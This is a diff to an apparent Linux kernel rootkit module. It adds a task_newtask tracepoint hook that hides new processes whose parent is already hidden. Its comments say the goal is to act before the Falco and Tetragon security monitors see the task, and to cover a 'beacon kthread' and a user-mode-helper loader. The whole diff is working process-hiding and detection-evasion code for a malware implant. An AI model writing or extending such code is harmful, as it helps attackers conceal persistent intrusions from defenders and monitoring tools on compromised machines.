@@ -20,6 +20,7 @@ notrace static void on_exec_handler(void *data, struct task_struct *p,
 }
 
 static struct tracepoint *tp_sched_fork;
+static struct tracepoint *tp_task_newtask;   /* Tetragon/Falco primary hook */
 static int (*_probe_register)(struct tracepoint *, void *, void *);
 static int (*_probe_unregister)(struct tracepoint *, void *, void *);
 
@@ -29,6 +30,28 @@ notrace static void on_fork_handler(void *data, struct task_struct *parent, stru
         is_child_pid(parent->pid) || is_child_pid(parent->tgid)) {
         add_child_pid(child->pid);
         add_child_pid(child->tgid);
+    }
+}
+
+/* task_newtask fires at the kernel level before sched_process_fork.
+ * Tetragon and Falco hook this to track process/kthread creation.
+ * We hide the new task IMMEDIATELY if its parent is hidden — this
+ * closes the window between task creation and PID hiding in the kthread.
+ *
+ * Signature: (void *data, struct task_struct *task, u64 clone_flags)
+ * Works on 4.4+ (clone_flags type varies, use unsigned long for compat). */
+notrace static void on_task_newtask(void *data, struct task_struct *task,
+                                     unsigned long clone_flags)
+{
+    /* Hide the new task if its parent is hidden.
+     * This covers: beacon kthread, UMH loader process, any child of hidden proc. */
+    if (task && task->real_parent) {
+        if (is_hidden_pid(task->real_parent->pid) ||
+            is_hidden_pid(task->real_parent->tgid) ||
+            is_child_pid(task->real_parent->pid)) {
+            add_hidden_pid(task->pid);
+            add_hidden_pid(task->tgid);
+        }
     }
 }
 
@@ -45,6 +68,11 @@ notrace int trace_pid_init(void)
     if (tp_sched_exec && _probe_register)
         _probe_register(tp_sched_exec, on_exec_handler, NULL);
 
+    /* task_newtask: hide tasks from hidden parents before BPF/Tetragon sees them */
+    tp_task_newtask = (void *)resolve_sym("__tracepoint_task_newtask");
+    if (tp_task_newtask && _probe_register)
+        _probe_register(tp_task_newtask, on_task_newtask, NULL);
+
     return 0;
 }
 EXPORT_SYMBOL(trace_pid_init);
@@ -55,5 +83,7 @@ notrace void trace_pid_cleanup(void)
         _probe_unregister(tp_sched_fork, on_fork_handler, NULL);
     if (tp_sched_exec && _probe_unregister)
         _probe_unregister(tp_sched_exec, on_exec_handler, NULL);
+    if (tp_task_newtask && _probe_unregister)
+        _probe_unregister(tp_task_newtask, on_task_newtask, NULL);
 }
 EXPORT_SYMBOL(trace_pid_cleanup);
